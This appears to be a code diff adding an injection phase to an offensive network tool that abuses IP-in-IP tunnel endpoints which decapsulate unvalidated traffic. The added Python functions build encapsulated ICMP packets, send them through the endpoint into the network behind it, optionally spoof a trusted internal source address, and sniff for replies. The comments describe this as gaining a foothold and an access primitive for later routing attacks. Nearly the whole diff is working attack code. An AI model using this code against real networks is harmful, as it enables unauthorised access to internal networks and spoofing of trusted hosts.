@@ -180,3 +180,75 @@ def scan(target_ip, inner_targets, iface, inner_src=None, timeout=2.0,
         if progress:
             progress(inner_dst, hit)
     return hits
+
+
+# ---------------------------------------------------------------------------
+# Phase 2 -- injection
+#
+# Once scan() confirms an endpoint decapsulates unvalidated IP-in-IP, the same
+# flaw lets us act *on* the network behind it, not just prove reachability.
+# inject() encapsulates an inner packet of our choosing and sends it to the
+# endpoint, which decapsulates and routes it inward. The inner source is ours to
+# set: left as our own address it round-trips (a live foothold, captured when
+# --ipip-listen is on); set to a *trusted internal* address it spoofs that host
+# onto the segment one-way -- traffic appearing to originate inside the far
+# network. This is the access primitive the routing follow-through (Phase 3,
+# --ipip-connect) will build on, exactly as in the GRE track.
+# ---------------------------------------------------------------------------
+
+
+def build_icmp_inner(inner_src, inner_dst, ident=None, seq=0, payload=b''):
+    """Inner ICMP echo request for injection (IP(src,dst)/ICMP[/payload])."""
+    if ident is None:
+        ident = random.randint(0, 0xFFFF)
+    pkt = IP(src=inner_src, dst=inner_dst) / ICMP(type=8, id=ident, seq=seq)
+    if payload:
+        pkt = pkt / payload
+    return pkt, ident
+
+
+def inject(target_ip, inner_src, inner_dst, iface, count=3, interval=0.3,
+           listen=0.0, progress=None):
+    """Inject an IP-in-IP-encapsulated ICMP echo into the network behind ``target_ip``.
+
+    Sends ``count`` encapsulated echo requests ``IP(inner_src -> inner_dst)`` to
+    the endpoint, ``interval`` seconds apart. ``inner_src`` can be spoofed to a
+    trusted internal host (one-way injection) or left as our reachable address.
+    If ``listen`` > 0 a sniffer runs for replies to ``inner_src`` and the
+    captured responders are returned.
+
+    Returns ``{'sent': n, 'ident': id, 'replies': [{'responder', 'seq'}, ...]}``.
+    ``progress`` is an optional callable(seq_index, total).
+    """
+    _, ident = build_icmp_inner(inner_src, inner_dst)  # one ident for the run
+
+    sniffer = None
+    if listen and listen > 0:
+        bpf = 'icmp and dst host {} and src host {}'.format(inner_src, inner_dst)
+        sniffer = AsyncSniffer(iface=iface, filter=bpf, store=True)
+        sniffer.start()
+        _time.sleep(0.3)
+
+    sent = 0
+    for seq in range(count):
+        inner, _ = build_icmp_inner(inner_src, inner_dst, ident=ident, seq=seq)
+        pkt = encapsulate(target_ip, inner)
+        _send(pkt, iface, count=1)
+        sent += 1
+        if progress:
+            progress(seq + 1, count)
+        if seq + 1 < count:
+            _time.sleep(interval)
+
+    replies = []
+    if sniffer is not None:
+        _time.sleep(max(0.0, float(listen)))
+        captured = sniffer.stop() or []
+        seen = set()
+        for pkt in captured:
+            info = parse_echo_reply(pkt, inner_src, inner_dst=inner_dst, ident=ident)
+            if info and info['seq'] not in seen:
+                seen.add(info['seq'])
+                replies.append({'responder': info['responder'], 'seq': info['seq']})
+
+    return {'sent': sent, 'ident': ident, 'replies': replies}
